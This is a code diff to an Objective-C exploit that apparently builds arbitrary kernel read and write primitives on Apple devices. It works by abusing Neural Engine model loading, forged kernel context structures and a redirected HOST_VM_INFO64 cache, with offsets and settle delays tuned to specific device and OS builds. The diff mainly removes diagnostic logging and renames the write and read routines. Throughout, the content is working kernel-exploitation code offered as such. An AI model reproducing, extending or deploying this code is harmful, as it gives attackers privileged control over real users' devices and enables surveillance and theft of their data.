-        if (!fieldWritten) {
-            [self emit:[NSString stringWithFormat:
-                @"EXACT_SCRATCH INTERRUPTED next=%lu pointer=%@ value=%@ elapsed_ms=%llu",
-                (unsigned long)i, Hex64(writes[i].address),
-                Hex64(writes[i].value), ElapsedMilliseconds(scratchStart)]];
-            return NO;
-        }
-        NSUInteger complete = i + 1;
-        BOOL stageComplete = complete == 4 || complete == 17 ||
-            complete == 35 || complete == 40 || complete == 44 ||
-            complete == 47 || complete == count;
-        if (stageComplete) {
-            NSString *phase = complete <= 4 ? @"root-context" :
-                complete <= 17 ? @"state-vector" : complete <= 35 ? @"procedure-graph" :
-                complete <= 40 ? @"destination" : complete <= 44 ? @"metadata" :
-                complete <= 47 ? @"helper-records" : @"bind-and-log";
-            [self emit:[NSString stringWithFormat:
-                @"EXACT_SCRATCH PROGRESS phase=%@ current=%lu total=%lu pointer=%@ value=%@ field_ms=%llu elapsed_ms=%llu",
-                phase, (unsigned long)complete, (unsigned long)count,
-                Hex64(writes[i].address), Hex64(writes[i].value),
-                ElapsedMilliseconds(fieldStart),
-                ElapsedMilliseconds(scratchStart)]];
-        }
+        if (!fieldWritten) return NO;
     }
     _exactScratchReady = YES;
     _exactDescriptorVectorNeedsRepair = NO;
-    [self emit:[NSString stringWithFormat:
-        @"EXACT_SCRATCH READY context=%@ procedure=%@ writes=%lu end=%@ elapsed_ms=%llu",
-        Hex64(context), Hex64(procedure), (unsigned long)count,
-        Hex64(exactEnd), ElapsedMilliseconds(scratchStart)]];
     return YES;
 }
 
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error {
-    uint64_t exactStart = mach_absolute_time();
     if (![self validateAlignedWriteAddress:address error:error]) return NO;
     uint64_t targetEnd = 0;
     if (__builtin_add_overflow(address, 8ULL, &targetEnd) ||
@@ -2086,22 +1852,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // requested value exactly. UINT64_MAX needs no destructive clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
         BOOL issued = transientTargetZero ?
-            [self bootstrapWrite64AtAddress:address value:value error:error] :
+            [self composedWrite64AtAddress:address value:value error:error] :
             [self write64MaxAtAddress:address value:value error:error];
         if (!issued) return NO;
-        NSString *route = ComposedExactWriteRoute(_profile);
         // H18 loadModelData can return before the final mapped store is
         // visible. Its hardware-bounded completion window does not apply to
         // the synchronous H12 post-store reject.
         if (_profile->zeroMapCount == 2) {
             usleep(1200 * 1000);
-            [self emit:[NSString stringWithFormat:
-                @"write64_exact settle_ms=1200 route=%@", route]];
         }
-        [self emit:[NSString stringWithFormat:
-            @"write64_exact PASS target=%@ value=%@ route=%@ transient_target_zero=%d total_ms=%llu",
-            Hex64(address), Hex64(value), route, transientTargetZero,
-            ElapsedMilliseconds(exactStart)]];
         return YES;
     }
     if (!_exactScratchReady &&
@@ -2112,9 +1871,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // primitive writes UINT64_MAX exactly without a destructive zero.
     if (value == UINT64_MAX) {
         if (![self write64MaxAtAddress:address value:value error:error]) return NO;
-        [self emit:[NSString stringWithFormat:
-            @"write64_exact PASS target=%@ value=%@ route=max_no_zero total_ms=%llu",
-            Hex64(address), Hex64(value), ElapsedMilliseconds(exactStart)]];
         return YES;
     }
 
@@ -2124,7 +1880,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const uint64_t descriptor = base + kExactDescriptorOffset;
     const uint64_t bindDescriptor =
         base + kExactBindSentinelDescriptorOffset;
-    const uint64_t descriptorVector = base + kExactDescriptorVectorOffset;
     const uint64_t logVector = base + kExactLogVectorOffset;
     const uint64_t logBuffer = base + kExactLogBufferOffset;
     uint64_t traceCounter = 0;
@@ -2136,9 +1891,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _exactScratchReady = NO;
         return NO;
     }
-    [self emit:[NSString stringWithFormat:
-        @"EXACT_WRITE TRACE_RESET counter=%@ skipped=%d",
-        Hex64(traceCounter), h12DirectZero]];
 
     if (_exactDescriptorVectorNeedsRepair) {
         const uint64_t repairOffsets[] = {
@@ -2147,7 +1899,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         };
         for (NSUInteger i = 0;
              i < sizeof(repairOffsets) / sizeof(repairOffsets[0]); ++i) {
-            if (![self bootstrapWrite64AtAddress:base + repairOffsets[i]
+            if (![self composedWrite64AtAddress:base + repairOffsets[i]
                                            value:descriptor
                                            error:error]) {
                 _exactScratchReady = NO;
@@ -2155,9 +1907,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             }
         }
         _exactDescriptorVectorNeedsRepair = NO;
-        [self emit:[NSString stringWithFormat:
-            @"EXACT_VECTOR REPAIRED vector=%@ slots=2 descriptor=%@",
-            Hex64(descriptorVector), Hex64(descriptor)]];
     }
 
     struct {
@@ -2179,41 +1928,28 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     EXACT_CONTROL(procedure + 0x118, address);
     EXACT_CONTROL(procedure + 0x120, targetEnd);
     EXACT_CONTROL(logVector + 0x10, logBuffer);
-    // This must be the final bootstrap control: output parsing loops while
+    // This must be the final composed control: output parsing loops while
     // procedure+0xa0 exceeds its next descriptor index.
     EXACT_CONTROL(procedure + 0xa0, 1);
 #undef EXACT_CONTROL
     NSCAssert(controlCount <= sizeof(controls) / sizeof(controls[0]),
               @"exact control write table overflow");
-    uint64_t controlsStart = mach_absolute_time();
-    [self emit:[NSString stringWithFormat:
-        @"EXACT_WRITE PLAN target=%@ value=%@ context=%@ procedure=%@ controls=%lu",
-        Hex64(address), Hex64(value), Hex64(context), Hex64(procedure),
-        (unsigned long)controlCount]];
     for (NSUInteger i = 0;
          i < controlCount; ++i) {
-        uint64_t controlStart = mach_absolute_time();
         BOOL h12SmallControl = h12DirectZero &&
             controls[i].value == 1 &&
             controls[i].address == procedure + 0xa0;
         BOOL controlWritten = h12SmallControl ?
             [self write64MaxAtAddress:controls[i].address
                                 value:controls[i].value error:error] :
-            [self bootstrapWrite64AtAddress:controls[i].address
+            [self composedWrite64AtAddress:controls[i].address
                                       value:controls[i].value error:error];
         if (!controlWritten) {
             _exactScratchReady = NO;
             return NO;
         }
-        [self emit:[NSString stringWithFormat:
-            @"EXACT_WRITE PROGRESS phase=control current=%lu total=%lu pointer=%@ value=%@ field_ms=%llu elapsed_ms=%llu",
-            (unsigned long)(i + 1), (unsigned long)controlCount,
-            Hex64(controls[i].address), Hex64(controls[i].value),
-            ElapsedMilliseconds(controlStart),
-            ElapsedMilliseconds(exactStart)]];
     }
-    uint64_t controlsMs = ElapsedMilliseconds(controlsStart);
-    // H18 reports a completed bootstrap load before its final stores are
+    // H18 reports a completed composed load before its final stores are
     // necessarily visible.  On a repeated exact invocation, procedure+0x40's
     // vector current still contained the prior post-append cursor when the
     // carrier started, so d395a8 treated it as full and attempted to free the
@@ -2221,7 +1957,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // become visible before consuming the graph.
     if (_profile->zeroMapCount == 2) {
         usleep(1200 * 1000);
-        [self emit:@"EXACT_WRITE CONTROL_SETTLE h18_pre_carrier_ms=1200"];
     }
 
     if (_exactWriteTemplate.length != 81920 ||
@@ -2275,19 +2010,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:29 error:error];
     }
 
-    [self emit:[NSString stringWithFormat:
-        @"write64_exact begin target=%@ value=%@ planes=%u/%u/%u/%u/%u/%u",
-        Hex64(address), Hex64(value), 97, 98, 103, 104,
-        callerProcedureLowPlane, callerProcedureHighPlane]];
-    uint64_t carrierStart = mach_absolute_time();
     KRWModelLoadResult *result = [_transport loadModelData:model
-        tag:[NSString stringWithFormat:@"exact-%016llx-%016llx",
-            address, value] error:error];
-    [self emit:[NSString stringWithFormat:
-        @"write64_exact transport loaded=%d exception=%d handle=%llu inputs=%u outputs=%u error=%@",
-        result.loaded, result.exceptionRaised, result.programHandle,
-        result.numInputs, result.numOutputs,
-        result.errorChain ?: @"missing-result"]];
+        tag:@"exact" error:error];
     if (!result ||
         ![self expectedFailResult:result op:@"write64_exact" error:error]) {
         _exactScratchReady = NO;
@@ -2296,11 +2020,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         return NO;
     }
-    uint64_t carrierMs = ElapsedMilliseconds(carrierStart);
-    [self emit:[NSString stringWithFormat:
-        @"write64_exact PASS target=%@ value=%@ transport=%@ transient_target_zero=0 controls_ms=%llu carrier_ms=%llu total_ms=%llu",
-        Hex64(address), Hex64(value), @"post-store-reject", controlsMs, carrierMs,
-        ElapsedMilliseconds(exactStart)]];
     // Every direct exact invocation borrows the read graph's aux/envelope
     // links for its descriptor vector. Force the next read to republish the
     // complete graph instead of retargeting a context whose links were lost.
@@ -2308,23 +2027,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
-- (BOOL)write64AtAddress:(uint64_t)address
-                    value:(uint64_t)value
-                    error:(NSError **)error {
-    return [self write64ExactAtAddress:address value:value error:error];
-}
-
 #pragma mark - Read relay
 
 - (BOOL)prepareReadContextForTarget:(uint64_t)address
                               error:(NSError **)error {
-    uint64_t setupStart = mach_absolute_time();
     uint64_t targetEnd = 0;
     if (!IsCanonicalKernelAddress(address) || (address & 3) || address < 0x40 ||
         __builtin_add_overflow(address, 0x30ULL, &targetEnd) ||
         !IsCanonicalKernelAddress(targetEnd)) {
         return [self fail:[NSString stringWithFormat:
-            @"bootstrap read target is not a canonical guarded address: %@",
+            @"ANE read target is not a canonical guarded address: %@",
             Hex64(address)]
                          code:30 error:error];
     }
@@ -2348,9 +2060,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                 &staticScratchEnd) &&
         _profile->scratchBase < _profile->traceRingCounter &&
         staticScratchEnd > _profile->traceRingBase;
-    const NSUInteger totalLoads =
-        (hasPostObjectLink ? 25 : 21) - (resetTraceCounter ? 0 : 1) -
-        (h12NativeReadCarrier ? 12 : 0);
     if (h12NativeReadCarrier) {
         uint64_t relay = 0;
         uint64_t relayEnd = 0;
@@ -2378,39 +2087,24 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:@"forged context exceeds pinned writable scratch"
                          code:31 error:error];
     }
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP PLAN target=%@ envelope=%@ context=%@ aux=%@ counter=%@ loads=%lu post_link=0x%x",
-        Hex64(address), Hex64(envelope), Hex64(f), Hex64(aux),
-        Hex64(counter), (unsigned long)totalLoads,
-        _profile->readPostObjectLinkOffset]];
-
     if (_readContextReady) {
-        uint64_t retargetStart = mach_absolute_time();
-        NSUInteger retargetLoads = 0;
         if (resetTraceCounter) {
             if (![self zero64AtAddress:counter error:error]) return NO;
-            retargetLoads = 1;
         }
         if (_readContextEnvelope != envelope) {
             if (hasPostObjectLink) {
                 uint64_t postObjectLink =
                     f + _profile->readPostObjectLinkOffset;
-                if (![self bootstrapWrite64AtAddress:
+                if (![self composedWrite64AtAddress:
                         postObjectLink + sizeof(uint64_t)
                                                value:envelope
                                                error:error]) return NO;
-                retargetLoads += 2;
             }
-            if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+            if (![self composedWrite64AtAddress:f + kReadEnvelopeOffset
                                            value:envelope
                                            error:error]) return NO;
-            retargetLoads += 2;
             _readContextEnvelope = envelope;
         }
-        [self emit:[NSString stringWithFormat:
-            @"READ_SETUP RETARGET context=%@ target=%@ loads=%lu elapsed_ms=%llu",
-            Hex64(f), Hex64(address), (unsigned long)retargetLoads,
-            ElapsedMilliseconds(retargetStart)]];
         return YES;
     }
 
@@ -2418,16 +2112,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // index first. H11 uses kernel linker padding, so it must not mutate that
     // unrelated live trace state. Only fields proven reachable from the
     // ca6d24 success path are written after this point.
-    NSUInteger completedLoads = 0;
     if (resetTraceCounter) {
         if (![self zero64AtAddress:counter error:error]) return NO;
-        completedLoads = 1;
     }
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP PROGRESS phase=reset current=%lu total=%lu pointer=%@ skipped=%d elapsed_ms=%llu",
-        (unsigned long)completedLoads, (unsigned long)totalLoads,
-        Hex64(counter), !resetTraceCounter,
-        ElapsedMilliseconds(setupStart)]];
     const uint64_t zeroFields[] = {
         f + 0xa0, f + 0xb0, f + 0xf0, f + 0x218, f + 0x238,
         childA + 0x198,
@@ -2443,86 +2130,37 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         sizeof(zeroFields) / sizeof(zeroFields[0]);
     for (NSUInteger i = 0; i < zeroFieldCount; ++i) {
         if (![self zero64AtAddress:zeroFields[i] error:error]) return NO;
-        ++completedLoads;
-        if (i == 2 || i == 6 || i + 1 == zeroFieldCount) {
-            [self emit:[NSString stringWithFormat:
-                @"READ_SETUP PROGRESS phase=zero current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-                (unsigned long)completedLoads, (unsigned long)totalLoads,
-                Hex64(zeroFields[i]),
-                ElapsedMilliseconds(setupStart)]];
-        }
     }
-    if (![self bootstrapWrite64AtAddress:f + 0x28 value:childA error:error]) return NO;
-    completedLoads += 2;
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-        (unsigned long)completedLoads, (unsigned long)totalLoads,
-        Hex64(f + 0x28),
-        ElapsedMilliseconds(setupStart)]];
-    if (![self bootstrapWrite64AtAddress:f + 0x30 value:childB error:error]) return NO;
-    completedLoads += 2;
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-        (unsigned long)completedLoads, (unsigned long)totalLoads,
-        Hex64(f + 0x30),
-        ElapsedMilliseconds(setupStart)]];
+    if (![self composedWrite64AtAddress:f + 0x28 value:childA error:error]) return NO;
+    if (![self composedWrite64AtAddress:f + 0x30 value:childB error:error]) return NO;
     if (!h12NativeReadCarrier) {
-        if (![self bootstrapWrite64AtAddress:aux + 0x48
+        if (![self composedWrite64AtAddress:aux + 0x48
                                        value:0x100 error:error]) return NO;
-        completedLoads += 2;
-        [self emit:[NSString stringWithFormat:
-            @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-            (unsigned long)completedLoads, (unsigned long)totalLoads,
-            Hex64(aux + 0x48),
-            ElapsedMilliseconds(setupStart)]];
     }
     if (hasPostObjectLink) {
         uint64_t postObjectLink = f + _profile->readPostObjectLinkOffset;
-        if (![self bootstrapWrite64AtAddress:postObjectLink
+        if (![self composedWrite64AtAddress:postObjectLink
                                        value:aux error:error]) return NO;
-        if (![self bootstrapWrite64AtAddress:postObjectLink + sizeof(uint64_t)
+        if (![self composedWrite64AtAddress:postObjectLink + sizeof(uint64_t)
                                        value:envelope error:error]) return NO;
-        completedLoads += 4;
-        [self emit:[NSString stringWithFormat:
-            @"READ_SETUP PROGRESS phase=post-pair current=%lu total=%lu root=%@ aux=%@ envelope=%@ elapsed_ms=%llu",
-            (unsigned long)completedLoads, (unsigned long)totalLoads,
-            Hex64(postObjectLink), Hex64(aux), Hex64(envelope),
-            ElapsedMilliseconds(setupStart)]];
     }
     _exactDescriptorVectorNeedsRepair = YES;
-    if (![self bootstrapWrite64AtAddress:f + kReadAuxLinkOffset
+    if (![self composedWrite64AtAddress:f + kReadAuxLinkOffset
                                    value:aux error:error]) return NO;
-    completedLoads += 2;
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-        (unsigned long)completedLoads, (unsigned long)totalLoads,
-        Hex64(f + kReadAuxLinkOffset), ElapsedMilliseconds(setupStart)]];
-    if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+    if (![self composedWrite64AtAddress:f + kReadEnvelopeOffset
                                    value:envelope error:error]) return NO;
     _readContextEnvelope = envelope;
     _readContextReady = YES;
-    [self emit:[NSString stringWithFormat:
-        @"READ_SETUP READY context=%@ aux=%@ target=%@ loads=%lu elapsed_ms=%llu",
-        Hex64(f), Hex64(aux), Hex64(address), (unsigned long)totalLoads,
-        ElapsedMilliseconds(setupStart)]];
     return YES;
 }
 
-- (BOOL)read64AtAddress:(uint64_t)address
-                   value:(uint64_t *)value
-                   error:(NSError **)error {
-    return [self bootstrapRead64AtAddress:address value:value error:error];
-}
-
-- (BOOL)bootstrapRead64AtAddress:(uint64_t)address
-                            value:(uint64_t *)value
-                            error:(NSError **)error {
-    uint64_t readStart = mach_absolute_time();
+- (BOOL)aneRead64AtAddress:(uint64_t)address
+                     value:(uint64_t *)value
+                     error:(NSError **)error {
     if (!self.ready && ![self initializeWithError:error]) return NO;
     if (![self prepareReadContextForTarget:address error:error]) return NO;
     const BOOL h12NativeReadCarrier =
         UsesH12NativeReadCarrier(_profile);
-    uint64_t setupMs = ElapsedMilliseconds(readStart);
     if ((h12NativeReadCarrier &&
          (!_nativeReadLayoutReady ||
           !H12NativeReadCarrierMatchesProfile(
@@ -2554,13 +2192,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // HOST_VM_INFO64 snapshot. 24B156 uses the enclosing frame's saved x27
     // (planes 235/236), while
     // 24A94425 writes its result object through saved x26 (planes 237/238).
-    // Both callers place the returned halves at +0x48/+0x90, and all six
-    // potentially touched qwords are captured below.
+    // Both callers place the returned halves at +0x48/+0x90. Capture all six
+    // potentially touched 8-byte words below.
     uint64_t forgedReadSink = relay;
     uint32_t readSinkLowPlane = _profile->readSinkLowPlane;
     uint32_t readSinkHighPlane = _profile->readSinkHighPlane;
-    uint32_t readContextLowPlane = 251;
-    uint32_t readContextHighPlane = readContextLowPlane + 1;
     if (readSinkHighPlane != readSinkLowPlane + 1 ||
         (h12NativeReadCarrier ? readSinkLowPlane != 235 :
          (readSinkLowPlane != 235 && readSinkLowPlane != 237))) {
@@ -2587,7 +2223,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // Sixteen back-to-back calls exceed the kernel's observed 2..10 request
     // cap. The returned bytes therefore equal slot 1's static cache. Freeze
     // its rate-limit bookkeeping before redirecting the backing pointer.
-    uint64_t preflightStart = mach_absolute_time();
     kern_return_t hostReturn = KERN_FAILURE;
     mach_msg_type_number_t hostCount = 0;
     NSData *primeSnapshot = HostVMInfo64Copy(kHostVMInfo64PrimeCalls,
@@ -2631,10 +2266,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // of the stable HOST_VM_INFO64 snapshot, rather than relying on an
         // unobservable write into the forged context.
         uint32_t gateCount = Read32(relayBefore, 0x70);
-        [self emit:[NSString stringWithFormat:
-            @"H12_COUNT relay=%@ aux=%@ count=0x%08x accepted=%d",
-            Hex64(relay), Hex64(relay + 0x28), gateCount,
-            gateCount <= 0x100]];
         if (gateCount > 0x100) {
             NSError *ignored = nil;
             [self zero64AtAddress:control + 8 error:&ignored];
@@ -2643,22 +2274,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                              code:37 error:error];
         }
     }
-    [self emit:[NSString stringWithFormat:
-        @"kread64 begin target=%@ relay=%@ control=%@ planes=%u/%u/%u/%u direct-copyout baseline_low=0x%08x baseline_high=0x%08x carrier_sha=%s profiled_sink=1 redirect_route=%@ cache_mode=frozen setup_ms=%llu preflight_ms=%llu",
-        Hex64(address), Hex64(relay), Hex64(control),
-        readSinkLowPlane, readSinkHighPlane,
-        readContextLowPlane, readContextHighPlane,
-        Read32(relayBefore, 0x48),
-        Read32(relayBefore, 0x90), _profile->readTemplateSHA256,
-        h12NativeReadCarrier ? @"h12_native_contiguous4" : @"native_pair",
-        setupMs, ElapsedMilliseconds(preflightStart)]];
-    uint64_t preflightMs = ElapsedMilliseconds(preflightStart);
     NSError *transportError = nil;
-    uint64_t carrierStart = mach_absolute_time();
     KRWModelLoadResult *result = [_transport loadModelData:model
-        tag:[NSString stringWithFormat:@"read-%016llx", address]
+        tag:@"read"
         error:&transportError];
-    uint64_t carrierMs = ElapsedMilliseconds(carrierStart);
 
     kern_return_t copyoutReturn = KERN_FAILURE;
     mach_msg_type_number_t copyoutCount = 0;
@@ -2666,20 +2285,17 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t decoded = relayAfter ?
         ((uint64_t)Read32(relayAfter, 0x90) << 32) |
             Read32(relayAfter, 0x48) : 0;
-    [self emit:[NSString stringWithFormat:
-        @"KREAD RAW observed=%@ target=%@", Hex64(decoded), Hex64(address)]];
 
-    // Bounded disassembly shows six potentially touched qwords relative to
-    // the profiled result sink: +0, +0x48, +0x90, +0xa0, +0xa8 and +0xc0.
+    // Bounded disassembly shows six potentially touched 8-byte words relative
+    // to the profiled result sink: +0, +0x48, +0x90, +0xa0, +0xa8 and +0xc0.
     // Snapshot and restore all six even when an invocation preserves one.
-    // Restore result-bearing qwords last.  On H18 a later ANE cleanup load can
-    // republish the combined high/count qword at +0x90 while the metadata
+    // Restore result-bearing words last. On H18 a later ANE cleanup load can
+    // republish the combined high/count word at +0x90 while the metadata
     // restores are still running; no model load follows the final +0x90
     // restore before the frozen-cache verification snapshot.
     const NSUInteger restoreOffsets[] = {0, 0xa0, 0xa8, 0xc0, 0x48, 0x90};
     BOOL restoreIssued = YES;
     NSError *firstRestoreError = nil;
-    uint64_t restoreStart = mach_absolute_time();
     NSData *relayRestored = nil;
     BOOL restoreVerified = NO;
     BOOL resetCurrent = YES;
@@ -2695,21 +2311,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // that cleanup from republishing owned relay bytes.
     if (needsAsyncReadSettle) {
         usleep(900 * 1000);
-        [self emit:[NSString stringWithFormat:
-            @"KREAD RESTORE_SETTLE profile=%s pre_restore_ms=900",
-            _profile->identifier]];
     }
     for (NSUInteger i = 0;
          i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]); ++i) {
         NSUInteger offset = restoreOffsets[i];
         NSError *oneError = nil;
         // Profiles without a safe direct-exact graph restore the owned
-        // relay through the bounded bootstrap carrier. H18 alone needs
+        // relay through the bounded composed carrier. H18 alone needs
         // the batch visibility settle below.
         BOOL composedExact = UsesComposedExactWrite(_profile);
         BOOL oneRestored =
                 composedExact ?
-            [self bootstrapWrite64AtAddress:relay + offset
+            [self composedWrite64AtAddress:relay + offset
                                       value:Read64(relayBefore, offset)
                                       error:&oneError] :
             [self write64ExactAtAddress:relay + offset
@@ -2719,10 +2332,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             restoreIssued = NO;
             if (!firstRestoreError) firstRestoreError = oneError;
         }
-        [self emit:[NSString stringWithFormat:
-            @"KREAD RESTORE current=%lu total=6 pointer=%@ elapsed_ms=%llu",
-            (unsigned long)(i + 1), Hex64(relay + offset),
-            ElapsedMilliseconds(restoreStart)]];
     }
     // A composed restore can return before its final stores are visible.
     // The metadata restores have time to land while later restores are
@@ -2730,32 +2339,27 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // window before comparing the frozen snapshot.
     if (needsAsyncReadSettle) {
         usleep(900 * 1000);
-        [self emit:[NSString stringWithFormat:
-            @"KREAD RESTORE_SETTLE profile=%s post_restore_ms=900",
-            _profile->identifier]];
     }
     relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
     restoreVerified = restoreIssued && relayRestored &&
         RelayBytesEqual(relayBefore, relayRestored,
                         _profile->hostVMInfo64Size);
     // A completed read can republish owned lanes after the first restore
-    // batch. Compare the snapshot, reapply only differing qwords, and
+    // batch. Compare the snapshot, reapply only differing 8-byte words, and
     // bound the retry count.
     if (needsAsyncReadSettle && restoreIssued && relayRestored &&
         !restoreVerified) {
         for (NSUInteger attempt = 1;
              attempt <= 2 && restoreIssued && !restoreVerified;
              ++attempt) {
-            NSUInteger retryCount = 0;
             for (NSUInteger i = 0;
                  i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]);
                  ++i) {
                 NSUInteger offset = restoreOffsets[i];
                 if (Read64(relayRestored, offset) ==
                     Read64(relayBefore, offset)) continue;
-                ++retryCount;
                 NSError *oneError = nil;
-                BOOL oneRestored = [self bootstrapWrite64AtAddress:
+                BOOL oneRestored = [self composedWrite64AtAddress:
                     relay + offset value:Read64(relayBefore, offset)
                     error:&oneError];
                 if (!oneRestored) {
@@ -2763,10 +2367,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     if (!firstRestoreError) firstRestoreError = oneError;
                     break;
                 }
-                [self emit:[NSString stringWithFormat:
-                    @"KREAD RESTORE_RETRY attempt=%lu pointer=%@ expected=%@",
-                    (unsigned long)attempt, Hex64(relay + offset),
-                    Hex64(Read64(relayBefore, offset))]];
             }
             if (!restoreIssued) break;
             usleep(900 * 1000);
@@ -2774,10 +2374,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             restoreVerified = relayRestored &&
                 RelayBytesEqual(relayBefore, relayRestored,
                                 _profile->hostVMInfo64Size);
-            [self emit:[NSString stringWithFormat:
-                @"KREAD RESTORE_RETRY_RESULT attempt=%lu fields=%lu verified=%d",
-                (unsigned long)attempt, (unsigned long)retryCount,
-                restoreVerified]];
         }
     }
     resetCurrent = [self zero64AtAddress:control + 8
@@ -2788,7 +2384,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // parser bookkeeping after loadModelData returns. Do not sample
         // the rearmed cache in that completion window.
         usleep(900 * 1000);
-        [self emit:@"KREAD REARM_SETTLE profile=iphone12,1-24B156 ms=900"];
     }
     NSData *relayRearmed = resetCurrent && resetLast ?
         HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
@@ -2830,20 +2425,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             resetCurrentError = finalCurrentError;
         if (!finalLast && !resetLastError)
             resetLastError = finalLastError;
-        [self emit:[NSString stringWithFormat:
-            @"KREAD RESTORE_REFRESH profile=%s frozen=%d verified=%d controls_rearmed=%d",
-            _profile->identifier, refreshFreezeCurrent, restoreVerified,
-            controlsRearmed]];
     }
-    uint64_t restoreMs = ElapsedMilliseconds(restoreStart);
-
-    [self emit:[NSString stringWithFormat:
-        @"kread64 copyout observed=%@ low=0x%08x high=0x%08x restore_mode=%@ restore_issued=%d restore_verified=%d controls_rearmed=%d carrier_ms=%llu restore_ms=%llu total_ms=%llu",
-        Hex64(decoded), relayAfter ? Read32(relayAfter, 0x48) : 0,
-        relayAfter ? Read32(relayAfter, 0x90) : 0,
-        h12NativeReadCarrier ? @"refresh-verified" : @"exact",
-        restoreIssued, restoreVerified, controlsRearmed,
-        carrierMs, restoreMs, ElapsedMilliseconds(readStart)]];
 
     if (!restoreIssued) {
         return [self fail:[NSString stringWithFormat:
@@ -2907,16 +2489,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
 
     if (value) *value = decoded;
-    [self emit:[NSString stringWithFormat:
-        @"kread64 PASS target=%@ value=%@ low=0x%08x high=0x%08x direct_copyout=1 relay_restore_mode=%@ transport=%@ setup_ms=%llu preflight_ms=%llu carrier_ms=%llu restore_ms=%llu total_ms=%llu",
-        Hex64(address), Hex64(decoded), Read32(relayAfter, 0x48),
-        Read32(relayAfter, 0x90),
-        @"exact",
-        completedLoad ? @"loaded" : [NSString stringWithFormat:
-            @"post-store-code%ld-underlying%u-stage%u",
-            (long)result.loadError.code, underlying.unsignedIntValue,
-            stage.unsignedIntValue], setupMs, preflightMs, carrierMs,
-        restoreMs, ElapsedMilliseconds(readStart)]];
     return YES;
 }
 
@@ -3039,7 +2611,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"bulk acknowledgement-cache freeze failed: %@; "
              "kr=0x%x count=%u cleanup=%@%@",
             ackError.localizedDescription ?: @"unknown", hostReturn,
-            hostCount, cleaned ? @"PASS" : @"FAIL",
+            hostCount, cleaned ? @"succeeded" : @"failed",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
@@ -3053,7 +2625,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // H12's carrier returns only after both stores are visible, so its
         // successful zero load can be released as soon as the cache confirms
         // the final pointer.
-        redirected = [self bootstrapWrite64AtAddress:ackControl + 0x18
+        redirected = [self composedWrite64AtAddress:ackControl + 0x18
                                                value:primaryPointerField
                                       zeroLoadResult:&ackZeroResult
                                        maxLoadResult:&ackMaxResult
@@ -3061,7 +2633,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     } else {
         // H18 must retain its bounded settle here: this cache cannot safely
         // observe its own temporarily zero pointer. iPad uses direct exact.
-        redirected = [self write64AtAddress:ackControl + 0x18
+        redirected = [self write64ExactAtAddress:ackControl + 0x18
                                       value:primaryPointerField
                                       error:&ackError];
     }
@@ -3086,9 +2658,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                         &observedEnd) &&
                 IsCanonicalKernelAddress(observedEnd);
             if (adoptable) {
-                [self emit:[NSString stringWithFormat:
-                    @"KBULK ADOPT primary=%@ expected=%@",
-                    Hex64(observedPointer), Hex64(originalData)]];
                 originalData = observedPointer;
                 _bulkReadOriginalData = originalData;
                 _bulkReadCurrentData = originalData;
@@ -3115,19 +2684,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:[NSString stringWithFormat:
             @"bulk acknowledgement-cache redirect failed: %@; cleanup=%@%@",
             ackError.localizedDescription ?: @"unknown",
-            cleaned ? @"PASS" : @"FAIL",
+            cleaned ? @"succeeded" : @"failed",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
-    [self releaseObservedLoadResult:ackZeroResult phase:@"ack-pointer-zero"];
-    [self releaseObservedLoadResult:ackMaxResult phase:@"ack-pointer-max"];
+    [self releaseObservedLoadResult:ackZeroResult];
